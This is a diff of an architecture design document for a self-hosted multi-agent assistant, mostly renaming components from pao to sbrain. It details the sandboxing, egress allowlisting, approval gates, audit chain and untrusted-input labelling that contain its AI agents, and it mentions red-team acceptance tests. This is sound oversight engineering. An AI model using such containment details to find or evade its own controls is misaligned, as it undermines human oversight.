 - **Per mission:** a fresh container from a digest-pinned image, `--runtime=runsc`, rootless, `--cap-drop ALL --security-opt no-new-privileges --read-only` with tmpfs `/tmp`, pids/mem/cpu limits, no docker socket, no host home. The work dir is a **fresh clone inside the container** from a host-side read-only bundle, never the host worktree, so host hooks and config are untouched [R:security §4.3].
 - **Hardened git** in the image: `core.hooksPath=/dev/null`, `core.fsmonitor=false`, `protocol.file.allow=never`, `safe.directory` pinned, no `includeIf` [R:coding-agents verification: CVE-2026-19592 class].
 - **Claude settings:** a fresh `CLAUDE_CONFIG_DIR` per mission from a template, mounted read-only for settings and hooks. `settingSources: []`, `strictMcpConfig: true`, `ENABLE_CLAUDEAI_MCP_SERVERS=false`, `CLAUDE_CODE_DISABLE_AUTO_MEMORY=1`, `DISABLE_AUTOUPDATER=1`, `ANTHROPIC_BASE_URL` = llmgw through the proxy, API-key auth with the mission virtual key. Not `--bare`, because hooks are needed [R:coding-agents verification].
-- **Network:** an `internal: true` docker network whose only peer is `pao-egress`, which applies a per-mission allowlist. `none`: llmgw only. `registries`: plus npm/PyPI/crates GET. `registries+docs`: plus listed doc hosts GET. Opaque tunnels are refused, and metadata and private ranges are blocked. Proxy auth uses the mission token, so the proxy knows which policy applies.
-- **The SDK callbacks are not the boundary.** `canUseTool` and `PreToolUse` in `pao-worker` call the gate for policy (accident prevention, approvals for the rare in-mission asks, telemetry). If `spawnClaudeCodeProcess` over `docker exec` does not work [UNVERIFIED], the SDK host runs inside the container. Security is unchanged, because the boundary is container + egress proxy + gate-held push.
+- **Network:** an `internal: true` docker network whose only peer is `sbrain-egress`, which applies a per-mission allowlist. `none`: llmgw only. `registries`: plus npm/PyPI/crates GET. `registries+docs`: plus listed doc hosts GET. Opaque tunnels are refused, and metadata and private ranges are blocked. Proxy auth uses the mission token, so the proxy knows which policy applies.
+- **The SDK callbacks are not the boundary.** `canUseTool` and `PreToolUse` in `sbrain-worker` call the gate for policy (accident prevention, approvals for the rare in-mission asks, telemetry). If `spawnClaudeCodeProcess` over `docker exec` does not work [UNVERIFIED], the SDK host runs inside the container. Security is unchanged, because the boundary is container + egress proxy + gate-held push.
 - **Results leave as data.** The worker exports `git bundle` of `agent/<mission>`, then runs the acceptance test command itself in a fresh container to fill `checks`. The gate's `github.push_branch` verifies `head_sha` and pushes from the host. `github.open_pr` is R2.
 
 ---
@@ -786,7 +786,7 @@ The design keeps one credential per cell per purpose: separate GitHub Apps, Slac
 |---|---|---|
 | **Web cockpit** (Tailscale Serve, installable PWA, phone and desktop) | Authoritative surface: **Decisions** inbox, **Chat** (any agent, both cells), **Activity/Audit**, **Controls** (freeze/resume, grants, sources, budgets). P1 adds Memory review, Missions, Spend | Both cells, owner only. Renders no remote resources. CSP `default-src 'self'`. Link previews off |
 | **Telegram bot** | Pings, `/freeze`, `/focus 2h`, personal-cell chat and R1/R2 approvals | Personal content: yes. **Pro content: never.** Only "2 decisions waiting (pro) → link" |
-| **`paoctl`** over Tailscale SSH (check mode) | Admin, policy, erasure, revoke, chat in the terminal, replay | Both cells |
+| **`sbrainctl`** over Tailscale SSH (check mode) | Admin, policy, erasure, revoke, chat in the terminal, replay | Both cells |
 
 **Disagreement with UX-4/UX-5** ("no custom UI in MVP"): I build a tiny server-rendered cockpit in the MVP. The approval surface must render from canonical params, bind passkeys to hashes and keep pro content off third-party chat processors. No chat app does those three things. It is about 1.2k LOC of htmx, not a dashboard.
 
@@ -850,7 +850,7 @@ Retention note for the pro cell: Anthropic "Covered Models" (Fable/Mythos) requi
 ### 11.1 Observability
 
 - **Activations table** (source of truth): session, tree, agent, mode, trigger, context item IDs (from `memory_access_log`), model calls (from the llmgw ledger), tokens, cost, output ID, proposed actions, decisions, wall time.
-- **`paoctl trace <tree>`** renders the whole tree: who read what, label evolution, every policy step. That is the audit and debugging view in one.
+- **`sbrainctl trace <tree>`** renders the whole tree: who read what, label evolution, every policy step. That is the audit and debugging view in one.
 - **Metrics** (Prometheus textfile or just SQL views): interrupts/day, approvals/day, % approved unmodified, time-to-decide, denials by reason, budget burn, Q-reader/router disagreement, extraction precision against corrections.
 - **OpenTelemetry is off by default** (`OTEL_SDK_DISABLED=true` everywhere). Some dependencies auto-export prompts when OTLP env vars exist [R:hermes verification]. An optional Phoenix sidecar per cell is allowed later, with prompt capture only in synthetic cells.
 - **Alerts** (to Telegram as pointers): scheduled job missed (each timer writes a heartbeat row, and a watchdog checks them), audit chain verify failure, auto-freeze, budget 80%, connector cursor stalled, backup failed.
@@ -877,14 +877,14 @@ Retention note for the pro cell: Anthropic "Covered Models" (Fable/Mythos) requi
 ### 11.3 Upgrades and supply chain
 
 - Python: `uv lock` with hashes and `--require-hashes` installs. Node: `npm ci` with lockfile and `--ignore-scripts` where possible. Images pinned by digest. **No auto-updates anywhere**, including Claude Code's.
-- **Weekly upgrade window** (`paoctl upgrade plan`): diff lockfiles, read advisories for the changed packages, run the replay suite, invariants and contract tests, then deploy. Security patches for TCB dependencies (psycopg, starlette, cryptography, py_webauthn, mitmproxy) go out the same day.
+- **Weekly upgrade window** (`sbrainctl upgrade plan`): diff lockfiles, read advisories for the changed packages, run the replay suite, invariants and contract tests, then deploy. Security patches for TCB dependencies (psycopg, starlette, cryptography, py_webauthn, mitmproxy) go out the same day.
 - **No third-party skills, plugins or MCP servers** in the control plane. Inside mission containers, only MCP servers we wrote, with tool-definition hashes pinned.
 
 ### 11.4 Backups, secrets, DR
 
 - **Backups:** nightly `pg_dump -Fc` per cell, plus the knowledge and policy repos, into **restic, one repository and key per cell**, to append-only targets: a rest-server with `--append-only` on a separate box, or an object-lock bucket. Monthly automated **restore test** into a scratch cluster, followed by invariants and audit-chain verify.
 - **Audit anchor:** daily head hash of each cell's `audit_log` sent to the off-box target and to the owner's Telegram (the hash only, no content).
-- **Secrets:** `pao-infra/secrets/<cell>.sops.yaml` (age recipients: the owner's hardware or laptop key plus the VPS host key for that cell). Deploy decrypts into `systemd-creds encrypt` blobs per unit. Rotation runbook per credential. `paoctl secrets audit` lists which unit can read what.
+- **Secrets:** `sbrain-infra/secrets/<cell>.sops.yaml` (age recipients: the owner's hardware or laptop key plus the VPS host key for that cell). Deploy decrypts into `systemd-creds encrypt` blobs per unit. Rotation runbook per credential. `sbrainctl secrets audit` lists which unit can read what.
 - **Host:** unattended security upgrades for the OS only, nftables default-deny, SSH only on `tailscale0` with check mode, no password auth, disk encryption where the provider allows it [UNVERIFIED per provider].
 
 ---
@@ -896,8 +896,8 @@ Retention note for the pro cell: Anthropic "Covered Models" (Fable/Mythos) requi
 **Setup.** Project **Runtime** with a synthetic repo `runtime-synth` (a small Python job scheduler with an ADR folder that includes "ADR-004 strategy plugin interface"). People: owner, Alex (PM, member of `project:runtime`), Bob. A mock Slack workspace (`mockslack`, an in-repo FastAPI app mimicking `conversations.history`, `chat.postMessage` and membership). Agents: `cos`, `lead-runtime`, `writer`, `qreader`.
 
 1. **t=0.** The fixture posts Alex → owner DM: *"Can Runtime support the new deadline-aware scheduling strategy by Friday? Need it for the demo."*
-2. `pao-conn@pro-synth-mockslack` polls and inserts into `raw_inbound` (a duplicate delivery is injected to prove dedup).
-3. `pao-core` normalizes, sanitizes and labels the item: `integrity=untrusted`, `compartments={dm:alex}`, sensitivity 1.
+2. `sbrain-conn@pro-synth-mockslack` polls and inserts into `raw_inbound` (a duplicate delivery is injected to prove dedup).
+3. `sbrain-core` normalizes, sanitizes and labels the item: `integrity=untrusted`, `compartments={dm:alex}`, sensitivity 1.
 4. The Q-reader returns `{item_kind: request, project: runtime, people:[alex], asks_owner: true, deadline: 2026-12-04, claimed_urgency: normal}`. The router assigns `project:runtime`, subscribes `cos`, and sets the tier candidate to `decide`.
 5. The CoS activation opens session S1 (label `{untrusted, {dm:alex}}`). The context pack contains the thread, Alex's entity card, open commitments with Alex (none), and Runtime's status card (confirmed claims). The label becomes `{dm:alex, project:runtime}`.
 6. The CoS calls `consult(lead-runtime, want=feasibility, "deadline-aware strategy by Fri?")`. The gate creates session S2 (depth 2, budget carved from the tree). The Lead runs `repo.search("Strategy")` and `repo.read("docs/adr/004-*.md")` (session tainted, harmless) and returns `ConsultAnswer{verdict: yes, est_effort: "1d", answer: "Plugin interface (ADR-004) fits; needs priority-queue change; no perf benchmark", citations:[ADR-004, scheduler/strategies.py]}`. The gate verifies the citations against S2's read log.
@@ -914,7 +914,7 @@ Retention note for the pro cell: Anthropic "Covered Models" (Fable/Mythos) requi
 11. The owner taps **Approve**. An approval row is created, bound to `bundle_hash`, expiring in 24 h.
 12. The outbox executor re-checks (not frozen, recipients still cleared, hash matches), consumes the approval, and executes idempotently: the mock `chat.postMessage` (token via systemd-creds), the commitment claim `status=confirmed, confirmed_approval=…`, and the task row. Audit entries are chained.
 13. Outbound capture: the connector sees the sent message, matches it to the execution by `client_msg_id`, and records it as `origin=owner_approved`. The Lead's subscription receives a `notice` that a commitment was made on Runtime.
-14. `paoctl trace <tree>` shows the full tree with labels, costs and decisions.
+14. `sbrainctl trace <tree>` shows the full tree with labels, costs and decisions.
 
 **Red-team twins (run in the same MVP, as acceptance tests):**
 
@@ -926,7 +926,7 @@ Retention note for the pro cell: Anthropic "Covered Models" (Fable/Mythos) requi
 
 ### 12.2 MVP in / out
 
-**In:** two cells instantiated (`pro-synth` active, `personal` booted empty for isolation tests); gate (registry, policy evaluation, approvals, R3 passkey, audit chain, freeze); llmgw (Anthropic + Google pass-through, budgets, cassettes); core (pipeline, activation trees, consult); runner (Q-reader, CoS, Lead, Writer); mockslack connector and executor; repo read tools over a mirror; cockpit (Decisions, Chat, Audit, Controls); Telegram pinger with `/freeze`; `paoctl` (trace, approve, freeze, resume, replay); BM25 + local embeddings; replay harness, invariants, red-team twins; systemd, nftables, Tailscale, sops and backups.
+**In:** two cells instantiated (`pro-synth` active, `personal` booted empty for isolation tests); gate (registry, policy evaluation, approvals, R3 passkey, audit chain, freeze); llmgw (Anthropic + Google pass-through, budgets, cassettes); core (pipeline, activation trees, consult); runner (Q-reader, CoS, Lead, Writer); mockslack connector and executor; repo read tools over a mirror; cockpit (Decisions, Chat, Audit, Controls); Telegram pinger with `/freeze`; `sbrainctl` (trace, approve, freeze, resume, replay); BM25 + local embeddings; replay harness, invariants, red-team twins; systemd, nftables, Tailscale, sops and backups.
 
 **Out (until later phases):** real integrations of any kind; standing grants (the tables and checks exist, but no grants are created, so the invariant tests cover the path); missions, worker and egress proxy; meeting intelligence; briefings beyond a basic daily digest; Codex/ACP; remote workers; memory consolidation and conflict detection (schema only); Memory review UI.
 
@@ -941,7 +941,7 @@ Retention note for the pro cell: Anthropic "Covered Models" (Fable/Mythos) requi
 | `runner`: Pydantic AI agents ×4, tool stubs, output schemas, prompts/charters | 1,000 + prompts | 4 d |
 | Connector + mockslack server + executor | 600 | 2 d |
 | Cockpit (htmx) + Telegram pinger + passkey registration | 1,300 | 5 d |
-| `paoctl` | 500 | 2 d |
+| `sbrainctl` | 500 | 2 d |
 | Deploy: systemd templates, nftables, Tailscale grants, sops/systemd-creds, restic | 400 | 3 d |
 | Tests: replay harness, invariants, red-team twins, gate property tests | 2,500 | 6 d |
 | **Total** | **≈12k** | **≈ 8–9 weeks part-time, ≈ 6 weeks full-time** [UNVERIFIED estimate] |
@@ -951,7 +951,7 @@ Retention note for the pro cell: Anthropic "Covered Models" (Fable/Mythos) requi
 | Phase | Adds | Useful because | Gate to enter |
 |---|---|---|---|
 | **P1 — Daily CoS on the personal cell** | Real **personal Tier-A, read-only** sources in the `personal` cell (personal Gmail in "Personal mode", Calendar via polling, personal GitHub), Telegram as a personal chat surface, commitment ledger and follow-up timers, daily briefing, Memory review UI, grant suggestions plus the first owner-created R1 grants, bridge projections (busy/free into pro-synth) | The owner gets real value from day-to-day personal comms with zero company data | MVP invariants green for 2 weeks; restore test passed |
-| **P2 — Execution plane** | `pao-worker` (TS, Claude Agent SDK), mission containers with runsc, `pao-egress`, `github.push_branch` via gate, `open_pr` R2, `code` then `deepcode`, Lead study missions, owner chat with EM, MissionBrief/Report | Real implementation missions on personal or synthetic repos | Container escape tests and contract tests green |
+| **P2 — Execution plane** | `sbrain-worker` (TS, Claude Agent SDK), mission containers with runsc, `sbrain-egress`, `github.push_branch` via gate, `open_pr` R2, `code` then `deepcode`, Lead study missions, owner chat with EM, MissionBrief/Report | Real implementation missions on personal or synthetic repos | Container escape tests and contract tests green |
 | **P3 — Professional cell goes real** | **New** cell `pro` (never convert `pro-synth`), ideally on its own VM or company infra; `company_policy.yaml` (providers, Vertex project, retention); Tier-B connectors read-only first (Slack internal app with user token; GitHub company App); then R2 sends with approval; meeting transcripts **import** only | Real work leverage, turned on with confidence because every control was exercised on synthetic data | **Written company policy**; the switch-on checklist in §13 passes |
 | **P4 — Meetings** | Imported transcripts → tool-less extraction with quote spans → proposed items; pre-meeting briefs; later local capture (Anarlog CLI) with a consent record enforced in code | Meeting follow-ups without note-taking | Policy for capture and retention (CNIL, consent) [R:meetings] |
 | **P5 — Scale-out and breadth** | Remote workers over Tailscale relay with mTLS, Firecracker on KVM hosts, Codex app-server driver (managed daemon), ACP breadth, `ultracode` (N worktrees + reviewer), egress TLS method/path rules for github.com | Parallel missions, GPU/company hosts | Relay API stable |
